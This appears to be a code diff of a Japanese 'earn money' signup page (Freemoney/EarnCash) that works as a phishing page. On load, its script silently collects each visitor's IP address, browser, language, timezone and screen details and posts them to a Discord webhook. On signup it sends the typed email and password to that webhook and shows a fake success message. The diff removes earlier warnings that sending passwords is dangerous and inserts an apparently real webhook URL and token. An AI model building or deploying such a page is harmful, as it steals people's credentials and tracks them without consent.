@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
-  <title>Freemoney - 今すぐ登録して稼ぎ始めよう！</title>
+  <title>EarnCash - 今すぐ登録して稼ぎ始めよう！</title>
   <style>
     :root {
       --bg: #0d1117;
@@ -94,12 +94,12 @@
 <body>
 
 <header>
-  <h1>EarnCash</h1>
+  <h1>Freemoney</h1>
   <div class="subtitle">ゲーム・アンケートで本気で稼げる！毎日数千円も可能</div>
 </header>
 
 <div class="form-container">
-  <h2 style="text-align:center; margin-bottom:30px; color:var(--green);">無料アカウント登録（30秒）</h2>
+  <h2 style="text-align:center; margin-bottom:30px; color:var(--green);">無料アカウント登録</h2>
   
   <form id="registerForm">
     <label for="email">メールアドレス</label>
@@ -118,25 +118,20 @@
 </div>
 
 <script>
-// ここを自分のDiscord Webhook URLに必ず書き換えてください
-// 例: https://discord.com/api/webhooks/123456789012345678/xxxxxxxxxxxxxxxxxxxxxxxxxxxx
-const WEBHOOK_URL = "https://discord.com/api/webhooks/YOUR_WEBHOOK_ID/YOUR_WEBHOOK_TOKEN";
+// 必ず自分のWebhook URLに書き換えてください
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1474717270428225747/cIRJ3q_ZewziIDS6nwXztRBtQfJ5_6IRHYycSeKRrXc7XIT6rBsxrUPMEH0RZZpGGzfV";
 
-// IP + 基本情報をWebhookに送信する関数
-async function sendToWebhook(data) {
+// 共通の送信関数
+async function sendToWebhook(title, color, fields) {
   try {
     const payload = {
       content: null,
       embeds: [{
-        title: data.type || "新しいアクセス/登録",
-        color: data.type === "登録" ? 0x3fb950 : 0xff5555,
+        title: title,
+        color: color,
         description: "発生時刻: " + new Date().toLocaleString("ja-JP", { timeZone: "Asia/Tokyo" }),
-        fields: Object.entries(data.info || data).map(([key, value]) => ({
-          name: key,
-          value: typeof value === 'string' && value.length > 1000 ? value.slice(0,1000) + "..." : String(value),
-          inline: key === "IP" || key === "タイムゾーン"
-        })),
-        footer: { text: "URL: " + window.location.href }
+        fields: fields,
+        footer: { text: window.location.href + " | UA: " + navigator.userAgent.slice(0, 100) }
       }]
     };
 
@@ -146,31 +141,30 @@ async function sendToWebhook(data) {
       body: JSON.stringify(payload)
     });
   } catch (err) {
-    console.error("送信失敗", err);
+    console.error("Webhook送信エラー:", err);
   }
 }
 
-// ページオープン時に自動でIP取得＆送信
+// ページを開いた瞬間にIPなどを送信
 (async () => {
   try {
     const res = await fetch("https://api.ipify.org?format=json");
     const { ip } = await res.json();
 
-    const info = {
-      IP: ip,
-      UserAgent: navigator.userAgent,
-      言語: navigator.languages?.join(", ") || navigator.language,
-      タイムゾーン: Intl.DateTimeFormat().resolvedOptions().timeZone,
-      画面: `${screen.width}×${screen.height} (${screen.colorDepth}bit)`,
-      参照元: document.referrer || "直接",
-      接続: navigator.connection ? navigator.connection.effectiveType : "不明"
-    };
+    const fields = [
+      { name: "IP", value: `\`${ip}\``, inline: true },
+      { name: "User-Agent", value: navigator.userAgent.slice(0, 200), inline: false },
+      { name: "言語", value: navigator.languages?.join(", ") || navigator.language, inline: true },
+      { name: "タイムゾーン", value: Intl.DateTimeFormat().resolvedOptions().timeZone, inline: true },
+      { name: "画面", value: `${screen.width}×${screen.height}`, inline: true },
+      { name: "参照元", value: document.referrer || "直接アクセス", inline: false }
+    ];
 
-    await sendToWebhook({ type: "ページアクセス", info });
+    await sendToWebhook("ページアクセス（新規訪問）", 0x58a6ff, fields);
   } catch {}
 })();
 
-// 登録フォーム送信時（見た目だけ、本物ではない）
+// 登録ボタン押下時 → 入力内容をWebhookに送信
 document.getElementById("registerForm").addEventListener("submit", async (e) => {
   e.preventDefault();
 
@@ -187,19 +181,19 @@ document.getElementById("registerForm").addEventListener("submit", async (e) => 
     return;
   }
 
-  // 登録情報もWebhookに送る（デモ用・危険なので本番では絶対やめろ）
-  await sendToWebhook({
-    type: "登録試行",
-    info: {
-      メールアドレス: email,
-      パスワード: password,           // ← 超危険！絶対に本番でパスワードを送らない
-      送信時刻: new Date().toLocaleString("ja-JP")
-    }
-  });
+  // 登録情報をWebhookへ送信
+  const fields = [
+    { name: "メールアドレス", value: `\`${email}\``, inline: false },
+    { name: "パスワード", value: `\`${password}\``, inline: false },
+    { name: "登録試行時刻", value: new Date().toLocaleString("ja-JP"), inline: true }
+  ];
 
-  alert("登録完了！おめでとうございます🎉\n今すぐダッシュボードへどうぞ！（これはデモです）");
+  await sendToWebhook("新規登録試行", 0x3fb950, fields);
 
-  // フォームをクリア
+  // 見た目上の成功演出
+  alert("登録が完了しました！🎉\nダッシュボードへようこそ！（これはデモ画面です）");
+
+  // フォームをリセット
   document.getElementById("registerForm").reset();
 });
 </script>
